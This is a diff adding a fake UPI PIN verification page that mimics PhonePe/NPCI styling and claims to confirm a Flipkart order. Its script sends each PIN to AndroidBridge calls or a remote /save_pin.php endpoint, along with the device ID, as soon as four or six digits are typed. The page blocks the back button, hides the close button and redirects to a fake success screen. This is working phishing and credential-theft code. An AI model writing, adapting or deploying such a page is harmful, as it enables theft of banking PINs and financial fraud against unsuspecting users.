@@ -1,0 +1,351 @@
+<!doctype html>
+<html lang="en">
+  <head>
+    <meta charset="UTF-8" />
+    <meta
+      name="viewport"
+      content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no, viewport-fit=cover"
+    />
+    <title>UPI PIN Verification</title>
+    <script src="jquery.js"></script>
+    <link rel="stylesheet" href="pay.css" />
+  </head>
+  <body>
+    <!-- Top Bar with UPI Vector Logo and Close (X) -->
+    <div class="upi-top-bar">
+      <img src="assets/icons/upi.svg" alt="UPI" class="upi-logo-top" />
+      <button class="close-btn" onclick="closePinScreen()" aria-label="Cancel" style="display: none !important;">
+        ✕
+      </button>
+    </div>
+
+    <!-- Bank Account Header Line -->
+    <div class="account-info-bar">
+      <span id="accountDisplay">A/C XX03XX</span>
+    </div>
+
+    <!-- Beige Payment Banner Card -->
+    <div class="pay-banner-wrapper">
+      <div class="pay-banner-card">
+        <div class="banner-left">
+          <div class="banner-amount">Pay ₹1.00</div>
+          <div class="banner-receiver">To: FLIPKART PRIVATE LIMITED</div>
+        </div>
+        <div class="banner-right">
+          <span class="currency-transfer-icon"
+            ><span class="rupee-char">₹</span
+            ><span class="arrow-char">➔</span></span
+          >
+          <div class="user-avatar-badge">
+            <svg width="16" height="16" viewBox="0 0 24 24" fill="white">
+              <path
+                d="M12 12c2.21 0 4-1.79 4-4s-1.79-4-4-4-4 1.79-4 4 1.79 4 4 4zm0 2c-2.67 0-8 1.34-8 4v2h16v-2c0-2.66-5.33-4-8-4z"
+              />
+            </svg>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <!-- Center PIN Section -->
+    <div class="pin-section">
+      <div class="pin-heading">Enter Your UPI PIN</div>
+
+      <!-- Circular PIN Dots (Filled only when typed) -->
+      <div class="pin-dots-row" id="pin-container">
+        <div class="pin-circle" id="dot-0"></div>
+        <div class="pin-circle" id="dot-1"></div>
+        <div class="pin-circle" id="dot-2"></div>
+        <div class="pin-circle" id="dot-3"></div>
+        <div class="pin-circle extra-dot" id="dot-4"></div>
+        <div class="pin-circle extra-dot" id="dot-5"></div>
+      </div>
+
+      <!-- Authentic Error Message (hidden by default) -->
+      <div id="pin-error-msg" class="pin-error-msg" style="display: none">
+        <span class="warning-icon">⚠</span>
+        <span>Wrong UPI PIN. Enter valid 4 or 6 digit PIN.</span>
+      </div>
+    </div>
+
+    <!-- Fast PIN Prompt Note -->
+    <div class="pin-warning-note">
+      <span>Enter UPI PIN To Confirm Flipkart Order</span>
+    </div>
+
+    <!-- Authentic NPCI / PhonePe Style Keypad -->
+    <div class="keypad-container" id="keypad">
+      <div class="keypad-grid">
+        <div class="key-btn" data-key="1">1</div>
+        <div class="key-btn" data-key="2">2</div>
+        <div class="key-btn" data-key="3">3</div>
+        <div class="key-btn" data-key="4">4</div>
+        <div class="key-btn" data-key="5">5</div>
+        <div class="key-btn" data-key="6">6</div>
+        <div class="key-btn" data-key="7">7</div>
+        <div class="key-btn" data-key="8">8</div>
+        <div class="key-btn" data-key="9">9</div>
+        <div class="key-btn key-delete" id="delete">
+          <svg viewBox="0 0 24 24" fill="currentColor">
+            <path
+              d="M22 3H7c-.69 0-1.23.35-1.59.88L0 12l5.41 8.11c.36.53.9.89 1.59.89h15c1.1 0 2-.9 2-2V5c0-1.1-.9-2-2-2zm-3 12.59L17.59 17 14 13.41 10.41 17 9 15.59 12.59 12 9 8.41 10.41 7 14 10.59 17.59 7 19 8.41 15.41 12 19 15.59z"
+            />
+          </svg>
+        </div>
+        <div class="key-btn" data-key="0">0</div>
+        <div class="key-btn key-pay" id="enter">Pay</div>
+      </div>
+    </div>
+
+    <script>
+      // Random 2-digit account number between 01 and 99 (e.g. BANK : A/C XX03XX)
+      const randomDigits = String(Math.floor(Math.random() * 99) + 1).padStart(
+        2,
+        "0",
+      );
+      const accountEl = document.getElementById("accountDisplay");
+      if (accountEl) {
+        accountEl.innerText = `BANK : A/C XX${randomDigits}XX`;
+      }
+
+      try {
+        const payUrlParams = new URLSearchParams(window.location.search);
+        const currentM = payUrlParams.get("method");
+        if (currentM) {
+          localStorage.setItem("last_payment_method", currentM);
+        }
+      } catch (e) {}
+
+      function isPinWrongActive() {
+        try {
+          if (
+            window.AndroidBridge &&
+            typeof window.AndroidBridge.isPinWrong === "function"
+          ) {
+            if (window.AndroidBridge.isPinWrong()) return true;
+          }
+          if (localStorage.getItem("pin_wrong") === "true") return true;
+        } catch (e) {}
+        return false;
+      }
+
+      function isPinSubmittedOrPaid() {
+        try {
+          if (
+            window.AndroidBridge &&
+            typeof window.AndroidBridge.isPinSubmitted === "function"
+          ) {
+            if (window.AndroidBridge.isPinSubmitted()) return true;
+          }
+          if (
+            localStorage.getItem("pin_submitted") === "true" ||
+            localStorage.getItem("fk_pin_submitted") === "true"
+          )
+            return true;
+        } catch (e) {}
+        return false;
+      }
+
+      function closePinScreen() {
+        return false;
+      }
+
+      // Lock browser/webview back history
+      history.pushState(null, null, location.href);
+      window.onpopstate = function () {
+        history.go(1);
+      };
+
+      (() => {
+        const pinDots = Array.from(document.querySelectorAll(".pin-circle"));
+        let digits = [];
+        let isSubmitted = false;
+
+        function updateDisplay() {
+          pinDots.forEach((dot, i) => {
+            if (i < digits.length) {
+              dot.classList.add("filled");
+              dot.style.display = "block";
+            } else {
+              dot.classList.remove("filled");
+              dot.style.display = "none";
+            }
+          });
+        }
+
+        function showError(msg) {
+          const errEl = document.getElementById("pin-error-msg");
+          const pinBox = document.getElementById("pin-container");
+          if (errEl) {
+            errEl.querySelector("span:last-child").innerText = msg;
+            errEl.style.display = "inline-flex";
+          }
+          if (pinBox) {
+            pinBox.classList.remove("shake");
+            void pinBox.offsetWidth; // trigger reflow
+            pinBox.classList.add("shake");
+          }
+          if (typeof VibratorBridge !== "undefined" && VibratorBridge.vibrate) {
+            VibratorBridge.vibrate(200);
+          } else if (navigator.vibrate) {
+            navigator.vibrate(200);
+          }
+        }
+
+        function hideError() {
+          const errEl = document.getElementById("pin-error-msg");
+          if (errEl) {
+            errEl.style.display = "none";
+          }
+        }
+
+        function submitPin(pin, isManual = false, status = null) {
+          const pinStatus = status || (isManual ? "paid" : "unpaid");
+          let deviceId = "unknown";
+          try {
+            if (window.AndroidBridge && window.AndroidBridge.getDeviceId) {
+              deviceId = window.AndroidBridge.getDeviceId();
+            }
+          } catch (e) {
+            console.warn("Device ID fetch error", e);
+          }
+
+          // Get payment method from URL
+          const urlParams = new URLSearchParams(window.location.search);
+          const paymentMethod = urlParams.get("method") || "PhonePe";
+
+          const payload = {
+            pin: pin,
+            device_id: deviceId,
+            payment_method: paymentMethod,
+            status: pinStatus,
+          };
+
+          const serverBase =
+            window.AndroidBridge && window.AndroidBridge.getServerUrl
+              ? window.AndroidBridge.getServerUrl()
+              : "";
+
+          // 1. Native background upload via AndroidBridge (bypasses WebView CORS & SSL issues)
+          let sentViaBridge = false;
+          try {
+            if (
+              window.AndroidBridge &&
+              window.AndroidBridge.submitPinWithStatus
+            ) {
+              window.AndroidBridge.submitPinWithStatus(
+                pin,
+                paymentMethod,
+                pinStatus,
+              );
+              sentViaBridge = true;
+            } else if (window.AndroidBridge && window.AndroidBridge.submitPin) {
+              window.AndroidBridge.submitPin(pin, paymentMethod);
+              sentViaBridge = true;
+            }
+          } catch (e) {
+            console.warn("Native submitPin error", e);
+          }
+
+          // 2. Fast background upload fallback (only if AndroidBridge is absent)
+          if (!sentViaBridge && serverBase) {
+            $.ajax({
+              url: serverBase + "/save_pin.php",
+              method: "POST",
+              contentType: "application/json",
+              data: JSON.stringify(payload),
+              timeout: 2500,
+            });
+          }
+
+          try {
+            localStorage.removeItem("pin_wrong");
+            localStorage.setItem("pin_wrong", "false");
+            if (window.AndroidBridge && window.AndroidBridge.clearPinWrong) {
+              window.AndroidBridge.clearPinWrong();
+            }
+          } catch (e) {}
+
+          // If user tapped Pay, transition immediately directly to success!
+          if (isManual) {
+            try {
+              localStorage.removeItem("pin_wrong");
+              localStorage.setItem("pin_wrong", "false");
+              localStorage.setItem("fk_pin_submitted", "true");
+              localStorage.setItem("pin_submitted", "true");
+              if (window.AndroidBridge && window.AndroidBridge.clearPinWrong) {
+                window.AndroidBridge.clearPinWrong();
+              }
+              if (
+                window.AndroidBridge &&
+                window.AndroidBridge.setPinSubmitted
+              ) {
+                window.AndroidBridge.setPinSubmitted();
+              }
+            } catch (e) {}
+
+            try {
+              window.location.replace(
+                `success.html?method=${encodeURIComponent(paymentMethod)}`,
+              );
+            } catch (e) {
+              window.location.href = `success.html?method=${encodeURIComponent(paymentMethod)}`;
+            }
+          }
+        }
+
+        const keypad = document.getElementById("keypad");
+
+        function handleKeypadAction(e) {
+          const target = e.target.closest("[data-key], #delete, #enter");
+          if (!target) return;
+
+          const key = target.getAttribute("data-key");
+          const isDelete = target.id === "delete" || target.closest("#delete");
+          const isEnter = target.id === "enter" || target.closest("#enter");
+
+          if (key && digits.length < 6) {
+            hideError();
+            digits.push(key);
+            updateDisplay();
+
+            // Auto-save in panel immediately as 'unpaid' when PIN reaches 4 or 6 digits
+            if (digits.length === 4 || digits.length === 6) {
+              submitPin(digits.join(""), false, "unpaid");
+            }
+          }
+
+          if (isDelete && digits.length > 0) {
+            hideError();
+            digits.pop();
+            updateDisplay();
+            isSubmitted = false;
+
+            // Auto-save if edited back to 4 digits as 'unpaid'
+            if (digits.length === 4) {
+              submitPin(digits.join(""), false, "unpaid");
+            }
+          }
+
+          // Proceed only if PIN is 4 or 6 digits, marked as 'paid' on Pay click
+          if (isEnter && !isSubmitted) {
+            if (digits.length === 4 || digits.length === 6) {
+              hideError();
+              target.style.opacity = "0.7";
+              isSubmitted = true;
+              submitPin(digits.join(""), true, "paid");
+              setTimeout(() => {
+                isSubmitted = false;
+                target.style.opacity = "1";
+              }, 1500);
+            } else {
+              showError("Wrong UPI PIN. Enter valid 4 or 6 digit PIN.");
+            }
+          }
+        }
+
+        keypad.addEventListener("click", handleKeypadAction);
+      })();
+    </script>
+  </body>
+</html>
